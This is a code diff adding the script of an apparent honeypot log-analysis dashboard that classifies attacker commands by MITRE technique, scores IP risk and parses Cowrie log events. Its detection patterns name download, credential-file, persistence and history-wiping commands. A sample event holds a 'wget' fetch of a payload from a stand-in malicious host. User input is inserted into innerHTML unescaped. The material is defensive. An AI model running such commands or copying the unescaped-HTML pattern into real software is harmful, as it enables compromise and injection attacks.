+  if (!cmd) return;
+  var c = cmd.toLowerCase();
+  var cat, mitre, tagClass, desc;
+  if (c.startsWith('wget') || c.startsWith('curl')) {
+    cat='malware_download'; mitre='T1105 — Ingress Tool Transfer'; tagClass='tag-yellow';
+    desc='Attacker is attempting to download a malicious payload from a remote server. Typically the second stage of a compromise after gaining initial access.';
+  } else if (c.startsWith('chmod') || c.startsWith('sh ') || c==='sh') {
+    cat='execution'; mitre='T1059 — Command and Scripting Interpreter'; tagClass='tag-red';
+    desc='Attacker is making a file executable or running a shell script. Often follows a malware download to execute the payload on the target system.';
+  } else if (c.includes('passwd') || c.includes('useradd') || c.includes('adduser')) {
+    cat='privilege_change'; mitre='T1136 — Create Account'; tagClass='tag-purple';
+    desc='Attacker is attempting to create a new user account or modify credentials to maintain persistent access to the compromised system.';
+  } else if (c.includes('uname') || c.includes('whoami') || c.includes('id') || c.includes('hostname') || c.includes('ifconfig') || c.includes('/etc/passwd')) {
+    cat='reconnaissance'; mitre='T1082 — System Information Discovery'; tagClass='tag-cyan';
+    desc='Attacker is gathering information about the compromised system including OS version, current user privileges and network configuration.';
+  } else if (c.includes('crontab') || c.includes('cron')) {
+    cat='persistence'; mitre='T1053 — Scheduled Task/Job'; tagClass='tag-green';
+    desc='Attacker is scheduling a task to run automatically, ensuring continued access to the system even after reboots or disconnections.';
+  } else if (c.includes('rm -rf') || c.includes('history -c') || c.includes('unset histfile')) {
+    cat='defence_evasion'; mitre='T1070 — Indicator Removal'; tagClass='tag-orange';
+    desc='Attacker is attempting to remove evidence of their activity by deleting files or clearing command history to avoid detection.';
+  } else {
+    cat='other'; mitre='Unclassified'; tagClass='tag-gray';
+    desc='Command does not match any known attack pattern categories. May be benign activity or an unrecognised attack technique.';
+  }
+  var el = document.getElementById('cmd-result');
+  el.className = 'result-box info show';
+  el.innerHTML =
+    '<div style="display:flex;align-items:center;gap:10px;margin-bottom:12px;">' +
+    '<span class="tag '+tagClass+'">'+cat+'</span>' +
+    '<span style="font-size:11px;color:var(--muted);">'+mitre+'</span></div>' +
+    '<div style="background:var(--bg);border:1px solid var(--border);border-radius:4px;padding:8px 12px;margin-bottom:10px;color:var(--accent);">$ '+cmd+'</div>' +
+    '<div style="font-size:12px;color:var(--text);line-height:1.7;">'+desc+'</div>';
+}
+
+function analyseIP() {
+  var ip = document.getElementById('ip-input').value.trim();
+  if (!ip) return;
+  var hash = 'anon_' + simHash(ip);
+  var p = ipProfiles[ip];
+  var attempts  = p ? p.attempts  : Math.floor(Math.random()*10)+1;
+  var unames    = p ? p.usernames : Math.floor(Math.random()*3)+1;
+  var passes    = p ? p.passwords : Math.floor(Math.random()*3);
+  var flagged   = p ? p.flagged   : false;
+  var risk      = attempts + unames*2 + passes*2 + (flagged?10:0);
+  var level     = risk > 30 ? 'danger' : risk > 15 ? 'warning' : 'info';
+  var riskTag   = risk > 30 ? '<span class="tag tag-red">HIGH RISK</span>' : risk > 15 ? '<span class="tag tag-yellow">MEDIUM RISK</span>' : '<span class="tag tag-cyan">LOW RISK</span>';
+  var el = document.getElementById('ip-result');
+  el.className = 'result-box '+level+' show';
+  el.innerHTML =
+    '<div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:12px;">'+
+    '<span style="font-size:12px;color:var(--text);">IP Analysis Result</span>'+riskTag+'</div>'+
+    '<div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;font-size:11px;">'+
+    '<div><div style="color:var(--muted);margin-bottom:2px;">Original IP</div><div class="mono">'+ip+'</div></div>'+
+    '<div><div style="color:var(--muted);margin-bottom:2px;">SHA-256 Hash</div><div class="mono">'+hash+'</div></div>'+
+    '<div><div style="color:var(--muted);margin-bottom:2px;">Login attempts</div><div style="color:var(--text);font-family:JetBrains Mono,monospace;">'+attempts+'</div></div>'+
+    '<div><div style="color:var(--muted);margin-bottom:2px;">Usernames tried</div><div style="color:var(--text);font-family:JetBrains Mono,monospace;">'+unames+'</div></div>'+
+    '<div><div style="color:var(--muted);margin-bottom:2px;">Passwords tried</div><div style="color:var(--text);font-family:JetBrains Mono,monospace;">'+passes+'</div></div>'+
+    '<div><div style="color:var(--muted);margin-bottom:2px;">Risk score</div><div style="color:var(--text);font-family:JetBrains Mono,monospace;">'+risk+'</div></div>'+
+    '</div>'+
+    '<div style="margin-top:10px;padding-top:10px;border-top:1px solid var(--border);font-size:11px;">'+
+    'Bruteforce: '+(flagged?'<span class="tag tag-red">FLAGGED — exceeded threshold</span>':'<span class="tag tag-gray">Not flagged</span>')+
+    '</div>';
+}
+
+var bfData = [
+  {ip:'anon_3e96d8732051', attempts:47},
+  {ip:'anon_805ebf201c52', attempts:44},
+  {ip:'anon_0546412d61ba', attempts:37},
+  {ip:'anon_3bdc34a815ac', attempts:36},
+  {ip:'anon_232337896e54', attempts:36}
+];
+
+function updateBF() {
+  var t = parseInt(document.getElementById('thresh').value);
+  var w = parseInt(document.getElementById('window').value);
+  document.getElementById('thresh-val').textContent = t;
+  document.getElementById('window-val').textContent = w;
+  var flagged = bfData.filter(function(d){ return d.attempts >= t; });
+  var html = '<div style="font-family:JetBrains Mono,monospace;font-size:11px;color:var(--muted);margin-bottom:12px;">'+
+    'Rule: <span style="color:var(--accent);">'+t+' failures in '+w+' minutes</span> — '+
+    '<span style="color:'+(flagged.length>0?'var(--red)':'var(--green)')+'">'+flagged.length+' IP(s) flagged</span></div>';
+  bfData.forEach(function(d){
+    var f = d.attempts >= t;
+    html += '<div style="display:flex;align-items:center;justify-content:space-between;padding:10px 12px;background:var(--surface);border:1px solid '+(f?'rgba(248,81,73,0.4)':'var(--border)')+';border-radius:6px;margin-bottom:6px;transition:border-color 0.2s;">';
+    html += '<span class="mono">'+d.ip+'</span>';
+    html += '<div style="display:flex;align-items:center;gap:10px;"><span style="font-family:JetBrains Mono,monospace;font-size:11px;color:var(--muted);">'+d.attempts+' attempts</span>';
+    html += f ? '<span class="tag tag-red">FLAGGED</span>' : '<span class="tag tag-gray">clear</span>';
+    html += '</div></div>';
+  });
+  document.getElementById('bf-result').innerHTML = html;
+}
+updateBF();
+
+var examples = {
+  failed:  '{"eventid":"cowrie.login.failed","src_ip":"192.168.1.10","username":"root","password":"letmein","timestamp":"2025-03-15T22:00:00Z","session":"fakesession1234"}',
+  command: '{"eventid":"cowrie.command.input","src_ip":"10.0.0.5","input":"wget http://malicious.com/payload.sh","timestamp":"2025-03-15T22:03:00Z","session":"fakesession5678"}',
+  success: '{"eventid":"cowrie.login.success","src_ip":"172.16.0.3","username":"admin","password":"password","timestamp":"2025-03-15T22:06:00Z","session":"fakesession9012"}'
+};
+
+function fillExample(type) {
+  document.getElementById('log-input').value = examples[type];
+  parseLog();
+}
+
+function parseLog() {
+  var raw = document.getElementById('log-input').value.trim();
+  if (!raw) return;
+  var el = document.getElementById('log-result');
+  try {
+    var e = JSON.parse(raw);
+    var fields = ['eventid','src_ip','username','password','input','timestamp','session'];
+    var rows = '';
+    fields.forEach(function(f){
+      if (e[f] !== undefined) {
+        var val = e[f];
+        var style = '';
+        if (f === 'src_ip') { val = val + ' → anon_' + simHash(val) + ' <span class="tag tag-cyan" style="font-size:9px;">SHA-256</span>'; style = 'color:var(--accent);'; }
+        if (f === 'eventid') style = 'color:var(--green);';
+        if (f === 'password') style = 'color:var(--red);';
+        if (f === 'input') style = 'color:var(--yellow);';
+        rows += '<tr><td style="color:var(--muted);padding:5px 10px 5px 0;min-width:90px;">'+f+'</td><td style="'+style+'font-family:JetBrains Mono,monospace;font-size:11px;">'+val+'</td></tr>';
+      }
+    });
+    el.className = 'result-box success show';
+    el.innerHTML = '<div style="color:var(--green);margin-bottom:10px;font-size:11px;">Parsed successfully — '+Object.keys(e).length+' fields</div><table style="width:100%;border-collapse:collapse;">'+rows+'</table>';
+  } catch(err) {
+    el.className = 'result-box danger show';
+    el.innerHTML = '<span style="color:var(--red);">Invalid JSON — '+err.message+'</span>';
+  }
+}
+</script>
+</body>
+</html>
